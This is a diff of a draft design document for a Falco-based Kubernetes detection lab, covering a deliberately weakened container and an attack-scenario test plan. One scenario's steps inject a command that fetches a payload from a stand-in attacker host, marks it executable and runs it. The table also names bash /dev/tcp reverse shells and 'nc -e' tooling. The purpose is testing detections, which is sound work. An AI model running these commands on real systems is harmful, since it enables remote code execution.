@@ -16,7 +16,7 @@ Version 0.1 (draft). Implements FR-LAB-01..04 and supports G1/G2.
 | Runs as | root (UID 0) | Needed so scenario 2 can actually read `/etc/shadow`. Falco's open-read rules fire on successful opens. |
 | Root filesystem | writable; **no** `emptyDir` on `/tmp` | "Drop and execute new binary" relies on the file being in the container's overlay upper layer. An `emptyDir` on `/tmp` would hide scenario 4 from that rule. |
 | ServiceAccount token | `automountServiceAccountToken: true`, SA with a read-only Role in `vuln-app` | Gives scenario 5 something to find. Documented as a deliberate weakness. |
-| Tools in image | `bash`, `curl`, `iputils-ping`; `DECISION`: `netcat-traditional` | `bash` for `/dev/tcp` reverse shell; `nc -e` only exists in the traditional netcat build and is needed if the Netcat RCE rule should fire too. |
+| Tools in image | `bash`, `curl`, `iputils-ping`, `netcat-traditional` (D-06) | `bash` for `/dev/tcp` reverse shell; `nc -e` only exists in the traditional netcat build and is needed if the Netcat RCE rule should fire too. |
 | Labels | `app.kubernetes.io/name: vulnerable-app` | Used by Service, ReplicaSet and an example allow-NetworkPolicy (see TC-ISO-03). |
 
 Deliberate weaknesses are listed in the app's README: command injection, root user, writable root filesystem, mounted SA token, extra tools in the image.
@@ -109,7 +109,7 @@ Common helper: `inject '<cmd>'` sends `curl -s "http://vulnerable-app.vuln-app.s
 - **Steps:** `inject 'curl -so /tmp/payload http://attacker.attacker.svc:8000/payload && chmod +x /tmp/payload && /tmp/payload'`.
 - **Expected detection:** Drop and execute new binary in container (executable in the overlay upper layer).
 - **Expected response:** full chain.
-- **Pass:** `/tmp/payload` hash recorded in `collection.json` if the pod still exists when evidence is collected (`DECISION`: copying files out of the container needs `pods/exec`, which RBAC does not grant; v1 records only what the API exposes).
+- **Pass:** evidence directory exists before `KestrelTerminated`, and `falco-event.json` names the dropped executable and its command line. The binary itself is not copied: that needs `pods/exec`, which RBAC does not grant (D-11). v1 records only what the API exposes; in-container capture is part of the ephemeral-container stretch goal.
 
 ### Scenario 5: Kubernetes API recon (T1613, T1552.007)
 
